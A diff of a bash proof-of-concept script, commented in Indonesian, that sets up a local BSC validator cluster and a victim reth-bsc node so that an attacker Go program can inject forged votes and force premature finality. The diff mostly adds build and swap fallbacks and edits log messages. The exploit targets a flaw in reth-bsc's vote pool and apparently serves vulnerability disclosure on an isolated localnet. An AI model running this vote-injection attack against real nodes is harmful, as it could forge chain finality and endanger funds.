@@ -1,16 +1,13 @@
+cat << 'EOF_POC' > poc.sh
 #!/usr/bin/env bash
 # ============================================================================
 # poc.sh — ONE-SHOT PoC: Premature Finality via Unverified P2P Vote Injection
 # Target   : reth-bsc (vote_pool.rs RC-1 + RC-2)
 # Chain    : LOCALNET terisolasi — validator cluster via bnb-chain/node-deploy
-# Topologi : validator (host, node-deploy) + victim reth-bsc (host bin / docker
-#            --network host) + attacker Go (host binary). Semua di 127.0.0.1.
+# Topologi : validator (host) + victim reth-bsc (host bin) + attacker Go (host)
 # Artefak  : poc-attack/audit-out/
 # Usage    : ./poc.sh | ./poc.sh clean
 # Exit     : 0 = premature finality terforge | 3 = tidak teramati | 1 = setup gagal
-# Override : RETH_SRC, RETH_BIN, DEPLOY_DIR, GENESIS_JSON, VALIDATOR_ENODE, QUORUM,
-#            VICTIM_RPC_PORT, ATTACK_PORT, OBSERVE/CONTROL/ATTACK/PERSIST_HEADS,
-#            RETH_FORCE_DOCKER=1, CLUSTER_RESET=1
 # ============================================================================
 set -uo pipefail
 
@@ -64,6 +61,18 @@ for bin in git curl python3 jq node npm; do
   command -v $bin >/dev/null || { echo "FATAL: butuh $bin di host"; exit 1; }
 done
 
+# Tambahkan SWAP 4GB jika RAM < 8GB (mencegah OOM saat make build di Codespaces)
+TOTAL_RAM_KB=$(grep MemTotal /proc/meminfo | awk '{print $2}')
+SWAP_KB=$(grep SwapTotal /proc/meminfo | awk '{print $2}')
+if [ "$TOTAL_RAM_KB" -lt 8000000 ] && [ "$SWAP_KB" -lt 4000000 ]; then
+  echo "    RAM < 8GB & SWAP < 4GB terdeteksi. Membuat SWAP 4GB sementara..."
+  sudo fallocate -l 4G /swapfile 2>/dev/null || dd if=/dev/zero of=/swapfile bs=1M count=4096
+  sudo chmod 600 /swapfile
+  sudo mkswap /swapfile >/dev/null 2>&1
+  sudo swapon /swapfile >/dev/null 2>&1 || true
+  echo "    SWAP aktif."
+fi
+
 # Go (attacker, create-validator, make geth) — install jika absen
 if ! command -v go >/dev/null; then
   echo "    go tidak ada — menginstall Go 1.24..."
@@ -113,14 +122,20 @@ RETH_BIN="${RETH_BIN:-}"
 [ -z "$RETH_BIN" ] && [ -x "$RETH_SRC/target/release/reth-bsc" ] && RETH_BIN="$RETH_SRC/target/release/reth-bsc"
 [ -z "$RETH_BIN" ] && [ -x "$RETH_SRC/target/maxperf/reth-bsc" ] && RETH_BIN="$RETH_SRC/target/maxperf/reth-bsc"
 
-# [0b/9] Binary victim belum ada -> make build host (sekali, 10-40 menit).
+# [0b/9] Binary victim belum ada -> make build host (WAJIB agar P2P 127.0.0.1 berfungsi).
 if [ -z "$RETH_BIN" ] && [ "${RETH_FORCE_DOCKER:-0}" != "1" ]; then
   echo "    Binary victim belum ada — 'make build' host (log: $OUT/victim-make.log)"
   if ( cd "$RETH_SRC" && make build ) >"$OUT/victim-make.log" 2>&1 && [ -x "$RETH_SRC/target/release/reth-bsc" ]; then
     RETH_BIN="$RETH_SRC/target/release/reth-bsc"
     echo "    OK — binary victim: $RETH_BIN"
   else
-    echo "    WARN: make build gagal — lanjut via docker build (log: $OUT/victim-make.log)"
+    echo "    make build gagal (OOM?). Mencoba 'cargo build -j 2' untuk hemat RAM (log: $OUT/victim-cargo.log)"
+    if ( cd "$RETH_SRC" && cargo build --release --bin reth-bsc -j 2 ) >"$OUT/victim-cargo.log" 2>&1 && [ -x "$RETH_SRC/target/release/reth-bsc" ]; then
+      RETH_BIN="$RETH_SRC/target/release/reth-bsc"
+      echo "    OK — binary victim: $RETH_BIN"
+    else
+      echo "    FATAL: Kedua cara build gagal. Pastikan RAM cukup (butuh ~8GB)."; exit 1
+    fi
   fi
 fi
 echo "    reth-bsc: $RETH_SRC  binary: ${RETH_BIN:-<docker build>}"
@@ -524,7 +539,6 @@ func main() {
     fmt.Println("ATTACKER STARTED")
     log.Root().SetHandler(log.StreamHandler(os.Stderr, log.TerminalFormat(false)))
     fmt.Println("ENODE:", enode)
-    fmt.Println("ENODE:", enode)
 
     inj := &injector{
         forgedAttack:  map[[48]byte]bool{},
@@ -709,12 +723,10 @@ fi
 # ---------------------------------------------------------------- [3/9] discovery adaptif
 echo "[3/9] Discovery: genesis + enode validator + quorum..."
 collect_enodes() {
-  # (1) StaticNodes config.toml — nodekey fix di keys/ => enode stabil lintas reset
   local found
   found=$(grep -rhoE "enode://[0-9a-f]{128}@[0-9.]+:[0-9]+" \
     "$DEPLOY_DIR"/.local/node*/config.toml 2>/dev/null | sort -u)
   [ -n "$found" ] && { echo "$found"; return 0; }
-  # (2) fallback: RPC admin_nodeInfo (validator hidup)
   local p e
   for p in 8545 8547 8549; do
     e=$(curl -s -m 2 -X POST -H 'Content-Type: application/json' \
@@ -775,7 +787,7 @@ echo "[4/9] Start VICTIM (reth-bsc)..."
 stop_victim
 rm -rf "$VICTIM_DATA"
 if [ -n "$RETH_BIN" ]; then
-  echo "    mode host-binary: $RETH_BIN"
+  echo "    mode host-binary: $RETH_BIN (P2P 127.0.0.1 AKAN berfungsi)"
   RUST_LOG="$RUST_LOG_VAL" nohup "$RETH_BIN" node \
     --chain "$GENESIS_JSON" --datadir "$VICTIM_DATA" \
     --port 30403 --discovery.port 30404 --nat none \
@@ -784,8 +796,7 @@ if [ -n "$RETH_BIN" ]; then
     "${TRUSTED[@]}" >"$OUT/victim.log" 2>&1 &
   VICTIM_PID=$!
 else
-  echo "    mode docker (build Dockerfile resmi reth-bsc; 20-60 menit pertama kali)..."
-  # Jaga context build tetap kecil (poc-attack berisi chaindata + clone bsc ratusan MB)
+  echo "    mode docker (HANYA jika binary tidak ada. P2P mungkin gagal di Codespaces)..."
   if ! grep -q "^poc-attack" "$RETH_SRC/.dockerignore" 2>/dev/null; then
     printf '\n# --- poc.sh: keep build context small ---\npoc-attack\ntarget\n.git\ndist\ndiag\n' >> "$RETH_SRC/.dockerignore"
   fi
@@ -825,9 +836,6 @@ done
   else docker logs "$VICTIM_CTR" 2>&1 | tail -40; fi
   echo "--- net_peerCount:"
   rpc_raw '{"jsonrpc":"2.0","method":"net_peerCount","params":[],"id":1}' "$VICTIM_RPC"; echo
-  echo "--- genesis hash victim vs miner(8545):"
-  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "$VICTIM_RPC" | jq -r '.result.hash // "null"'
-  rpc_raw '{"jsonrpc":"2.0","method":"eth_getBlockByNumber","params":["0x0",false],"id":1}' "http://127.0.0.1:8545" | jq -r '.result.hash // "null"'
   exit 1
 }
 echo "    victim di blok $V"
@@ -845,7 +853,7 @@ echo "{\"phase\":\"checkpoint1\",\"finalized_before\":$F_PRE,\"finalized_after\"
 if [ "$F_POST" -gt "$F_PRE" ] 2>/dev/null; then
   echo "    CHECKPOINT-1 OK (finalized $F_PRE -> $F_POST)"
 else
-  echo "    !! CHECKPOINT-1 GAGAL dalam 90s — window mungkin tertutup (keterbatasan setup). Run tetap dilanjutkan untuk transkrip jujur."
+  echo "    !! CHECKPOINT-1 GAGAL dalam 300s — window mungkin tertutup. Run tetap dilanjutkan."
 fi
 
 # ---------------------------------------------------------------- [7/9] BEFORE
@@ -893,3 +901,4 @@ echo "Artefak : $OUT/"
 echo "Teardown: ./poc.sh clean"
 echo "===================================================================="
 exit "${ARC:-3}"
+EOF_POC
